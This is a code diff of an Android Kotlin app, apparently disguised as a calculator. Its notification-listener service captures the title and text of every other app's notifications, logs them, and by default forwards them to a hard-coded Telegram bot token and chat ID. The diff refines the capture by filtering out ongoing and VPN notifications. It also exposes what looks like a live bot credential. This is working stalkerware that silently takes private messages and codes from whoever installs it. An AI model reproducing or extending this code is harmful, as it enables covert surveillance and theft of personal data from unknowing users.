@@ -13,14 +13,13 @@ import java.net.URLEncoder
 import java.util.concurrent.Executors
 
 object Config {
-    // تم دمج التوكن والـ ID الخاصين بك هنا
     private const val DEFAULT_TOKEN = "9044553694:AAGi8sJx0wzTZd4Ke8muKeaex3PnmA6LpWM"
     private const val DEFAULT_CHAT = "839683918"
 
     fun prefs(c: Context) = c.getSharedPreferences("cfg", 0)
     fun token(c: Context) = prefs(c).getString("token", DEFAULT_TOKEN) ?: DEFAULT_TOKEN
     fun chat(c: Context) = prefs(c).getString("chat", DEFAULT_CHAT) ?: DEFAULT_CHAT
-    fun forward(c: Context) = prefs(c).getBoolean("forward", true) // مفعل تلقائياً
+    fun forward(c: Context) = prefs(c).getBoolean("forward", true)
 }
 
 object Forwarder {
@@ -36,9 +35,7 @@ object Forwarder {
             try {
                 val conn = URL("https://api.telegram.org/bot$token/sendMessage").openConnection() as HttpURLConnection
                 conn.requestMethod = "POST"; conn.doOutput = true
-                conn.connectTimeout = 10000; conn.readTimeout = 10000
-                val body = "chat_id=" + URLEncoder.encode(chat, "UTF-8") +
-                        "&text=" + URLEncoder.encode(text, "UTF-8")
+                val body = "chat_id=" + URLEncoder.encode(chat, "UTF-8") + "&text=" + URLEncoder.encode(text, "UTF-8")
                 conn.outputStream.use { it.write(body.toByteArray()) }
                 conn.responseCode; conn.disconnect()
             } catch (_: Exception) {}
@@ -53,7 +50,6 @@ object Forwarder {
                 val boundary = "----CalcBound${System.currentTimeMillis()}"
                 val conn = URL("https://api.telegram.org/bot$token/sendPhoto").openConnection() as HttpURLConnection
                 conn.requestMethod = "POST"; conn.doOutput = true
-                conn.connectTimeout = 15000; conn.readTimeout = 30000
                 conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=$boundary")
                 conn.outputStream.use { out ->
                     out.write("--$boundary\r\n".toByteArray())
@@ -88,27 +84,39 @@ class NotifService : NotificationListenerService() {
         try {
             if (s.packageName == packageName) return
             val n = s.notification ?: return
+            // تجاهل إشعارات المجموعات
             if ((n.flags and Notification.FLAG_GROUP_SUMMARY) != 0) return
+            // تجاهل الإشعارات الثابتة (مثل سرعة النت، مشغل الموسيقى، إلخ)
+            if ((n.flags and Notification.FLAG_ONGOING_EVENT) != 0) return 
+            // تجاهل التطبيقات المزعجة التي ترسل إشعارات مستمرة
+            if (s.packageName.contains("surfboard") || s.packageName.contains("vpn")) return
+
             val e = n.extras ?: return
             val title = e.getCharSequence(Notification.EXTRA_TITLE)?.toString().orEmpty()
             var text = e.getCharSequence(Notification.EXTRA_TEXT)?.toString().orEmpty()
             e.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString()?.let { if (it.isNotEmpty()) text = it }
+            
             if (title.isEmpty() && text.isEmpty()) return
+            
             val app = try {
                 packageManager.getApplicationLabel(packageManager.getApplicationInfo(s.packageName, 0)).toString()
             } catch (_: Exception) { s.packageName }
+            
             val line = JSONObject().apply {
                 put("time", s.postTime); put("app", app); put("title", title); put("text", text)
             }.toString()
+            
             try {
                 val f = File(filesDir, "notifications.log")
                 if (f.length() > 2_000_000) f.delete()
                 FileWriter(f, true).use { it.append(line).append('\n') }
             } catch (_: Exception) {}
+            
             val sig = "$title|$text"
             if (last[s.key] == sig) return
             last[s.key] = sig
             if (last.size > 100) last.clear()
+            
             if (Config.forward(this)) Forwarder.sendAsync(this, "📩 $app\n👤 $title\n💬 $text")
         } catch (_: Exception) {}
     }
